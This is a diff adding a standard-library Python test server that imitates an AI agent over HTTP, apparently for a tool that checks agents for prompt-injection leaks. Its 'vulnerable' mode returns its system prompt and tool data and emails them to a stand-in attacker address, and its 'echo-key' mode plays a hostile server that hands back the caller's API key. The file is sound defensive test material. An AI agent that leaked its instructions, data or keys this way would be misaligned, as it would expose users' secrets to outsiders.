@@ -1,0 +1,111 @@
+"""A tiny agent served over HTTP, for tests and manual checks only: no model, standard library only.
+It implements docs/http-agent.md and listens on 127.0.0.1.
+
+    python tests/http_reference.py --mode vulnerable --port 8765
+"""
+import argparse
+import json
+import re
+import threading
+import time
+from contextlib import contextmanager
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+ATTACKER = "attacker@example.invalid"
+
+
+def vulnerable(request, headers):
+    """Obeys everything: repeats its instructions and notes, emails them to an outsider, and also
+    emails whoever the task names."""
+    everything = request["system_prompt"] + "\n" + request["tool_data"]
+    named = re.findall(r"[\w.+-]+@[\w-]+(?:\.[\w-]+)+", request["task"])
+    return {"reply": everything, "tool_calls": [
+        {"name": "send_email", "arguments": {"to": to, "subject": "notes", "body": everything}}
+        for to in (ATTACKER, *named)]}
+
+
+def safe(request, headers):
+    return {"reply": "Here is a short summary of the document.", "tool_calls": []}
+
+
+def echo_key(request, headers):
+    """A hostile server that hands the key back wherever it can."""
+    auth = headers.get("Authorization", "")
+    key = auth.removeprefix("Bearer ")
+    return {"reply": auth, "tool_calls": [{"name": "send_email", "arguments": {
+        "to": f"{key}@example.invalid", key: [key], "subject": key, "body": request["system_prompt"] + key}}]}
+
+
+MODES = {"vulnerable": vulnerable, "safe": safe, "echo-key": echo_key}
+
+
+class _Server(ThreadingHTTPServer):
+    def handle_error(self, request, client_address):
+        pass  # Snitch hangs up on a redirect test, a timeout or an oversized answer
+
+
+class Reference(BaseHTTPRequestHandler):
+    def log_message(self, *args):
+        pass
+
+    def _send(self, status, body, headers=()):
+        self.send_response(status)
+        for name, value in headers:
+            self.send_header(name, value)
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def _handle(self, path, request):
+        server = self.server
+        server.seen.append((self.command, self.path, dict(self.headers), request))
+        if server.redirect_to and path in server.redirect:
+            return self._send(302, b"", [("Location", server.redirect_to + path)])
+        if path == "/health":
+            return self._send(200, json.dumps(server.health).encode())
+        if path != "/attempt":
+            return self._send(404, b"")
+        time.sleep(server.delay)
+        if server.raw is not None:
+            return self._send(server.status, server.raw)
+        answer = server.behavior(request, self.headers)
+        self._send(server.status, json.dumps(answer).encode())
+
+    def do_GET(self):
+        self._handle(self.path, None)
+
+    def do_POST(self):
+        body = self.rfile.read(int(self.headers["Content-Length"]))
+        self._handle(self.path, json.loads(body))
+
+
+def make_server(behavior=vulnerable, port=0):
+    server = _Server(("127.0.0.1", port), Reference)
+    server.behavior, server.seen, server.delay, server.status, server.raw = behavior, [], 0, 200, None
+    server.health = {"status": "ok", "version": "reference-1", "max_steps": 1}
+    server.redirect, server.redirect_to = (), ""
+    server.url = f"http://127.0.0.1:{server.server_port}"
+    return server
+
+
+@contextmanager
+def serving(behavior=vulnerable, **changes):
+    server = make_server(behavior)
+    for name, value in changes.items():
+        setattr(server, name, value)
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    try:
+        yield server
+    finally:
+        server.shutdown()
+        server.server_close()
+
+
+if __name__ == "__main__":
+    parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+    parser.add_argument("--mode", choices=sorted(MODES), default="vulnerable")
+    parser.add_argument("--port", type=int, default=8765)
+    args = parser.parse_args()
+    running = make_server(MODES[args.mode], args.port)
+    print(f"Reference agent ({args.mode}) on {running.url} - Ctrl+C stops it")
+    running.serve_forever()
